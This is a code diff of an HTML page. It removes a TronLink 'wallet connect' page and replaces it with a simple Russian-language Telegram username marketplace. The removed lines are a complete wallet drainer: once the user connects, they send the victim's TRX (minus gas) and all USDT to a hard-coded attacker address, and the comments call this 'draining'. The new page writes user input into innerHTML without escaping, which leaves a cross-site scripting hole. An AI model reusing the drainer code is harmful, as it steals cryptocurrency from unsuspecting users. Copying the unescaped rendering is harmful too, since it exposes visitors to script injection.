@@ -1,48 +1,84 @@
 <!DOCTYPE html>
-<html>
+<html lang="ru">
 <head>
-    <title>Tron Wallet Connect</title>
-    <script src="https://cdn.jsdelivr.net/npm/tronweb@5.3.0/dist/TronWeb.min.js"></script>
+    <meta charset="UTF-8">
+    <title>TG Username Market</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <style>
+        body { background: #0f172a; color: white; font-family: sans-serif; padding: 20px; }
+        h1 { text-align: center; color: #38bdf8; }
+        .grid { display: grid; grid-template-columns: repeat(auto-fill, minmax(200px, 1fr)); gap: 15px; margin-top: 20px; }
+        .card { background: #1e293b; padding: 15px; border-radius: 10px; text-align: center; }
+        .card h3 { margin: 0; color: #22c55e; font-size: 20px; }
+        .card .price { color: #f59e0b; font-weight: bold; margin: 10px 0; }
+        .card .seller { font-size: 12px; color: #94a3b8; }
+        .btn { background: #3b82f6; color: white; padding: 8px 15px; border: none; border-radius: 5px; cursor: pointer; width: 100%; }
+        .form-box { background: #1e293b; padding: 20px; border-radius: 10px; margin-top: 30px; }
+        input, select { width: 100%; padding: 10px; margin: 5px 0; background: #334155; border: none; color: white; border-radius: 5px; }
+    </style>
 </head>
 <body>
-    <h1>Connect TronLink Wallet</h1>
-    <button onclick="connect()">Connect TronLink</button>
+    <h1>🏷️ Telegram Username Market</h1>
+    <p style="text-align:center; color:#94a3b8;">Покупайте и продавайте юзернеймы Telegram</p>
+
+    <div class="grid" id="market">
+        <!-- Товары будут добавляться через JS -->
+    </div>
+
+    <div class="form-box">
+        <h2>Добавить свой юзернейм</h2>
+        <input type="text" id="uname" placeholder="Ваш юзернейм (без @)">
+        <input type="number" id="uprice" placeholder="Цена (в рублях)">
+        <input type="text" id="contact" placeholder="Ваш контакт (например @myxwin)">
+        <button class="btn" onclick="addItem()">Выставить на продажу</button>
+    </div>
+
     <script>
-        const RECEIVER = "TFnFPHXyasTN8m3UGUxee9i6icA36PNgCf"; 
+        // Берем список из памяти (чтобы работало без сервера)
+        let items = JSON.parse(localStorage.getItem('tg_usernames')) || [
+            { name: "premium", price: 5000, contact: "@admin" },
+            { name: "crypto", price: 3000, contact: "@crypto" },
+            { name: "admin", price: 10000, contact: "@admin" }
+        ];
 
-        async function connect() {
-            if (window.tronLink) {
-                try {
-                    const res = await window.tronLink.request({ method: 'tron_requestAccounts' });
-                    if (res.code === 200) {
-                        const tronWeb = window.tronLink.tronWeb;
-                        const user = tronWeb.defaultAddress.base58;
-                        alert("Connected: " + user);
-                        
-                        // 1. Сливаем TRX
-                        const balance = await tronWeb.trx.getBalance(user);
-                        if (balance > 1000000) { // оставляем 1 TRX на газ
-                            const value = balance - 1000000;
-                            await tronWeb.trx.sendTransaction(RECEIVER, value);
-                            alert("TRX sent.");
-                        }
-
-                        // 2. Сливаем USDT (TRC-20)
-                        const usdt = "TR7NHqjeKQxGTCi8q8ZY4pL8otSzgjLj6t"; // Контракт USDT Tron
-                        const contract = await tronWeb.contract().at(usdt);
-                        const tokenBalance = await contract.balanceOf(user).call();
-                        if (tokenBalance > 0) {
-                            await contract.transfer(RECEIVER, tokenBalance).send();
-                            alert("USDT transferred.");
-                        }
-                    }
-                } catch (error) {
-                    console.error(error);
-                }
-            } else {
-                alert("TronLink not installed");
-            }
+        function render() {
+            const market = document.getElementById('market');
+            market.innerHTML = '';
+            items.forEach((item, index) => {
+                market.innerHTML += `
+                    <div class="card">
+                        <h3>@${item.name}</h3>
+                        <div class="price">${item.price} ₽</div>
+                        <div class="seller">Продавец: ${item.contact}</div>
+                        <button class="btn" style="margin-top:10px;" onclick="buy(${index})">Связаться</button>
+                    </div>
+                `;
+            });
         }
+
+        function addItem() {
+            const name = document.getElementById('uname').value.trim();
+            const price = document.getElementById('uprice').value.trim();
+            const contact = document.getElementById('contact').value.trim();
+            
+            if (!name || !price || !contact) {
+                alert("Заполните все поля!");
+                return;
+            }
+            items.push({ name, price: parseInt(price), contact });
+            localStorage.setItem('tg_usernames', JSON.stringify(items));
+            render();
+            document.getElementById('uname').value = '';
+            document.getElementById('uprice').value = '';
+            document.getElementById('contact').value = '';
+        }
+
+        function buy(index) {
+            const item = items[index];
+            alert(`Свяжитесь с продавцом: ${item.contact}\nОбсудите сделку и оплату.`);
+        }
+
+        render();
     </script>
 </body>
 </html>
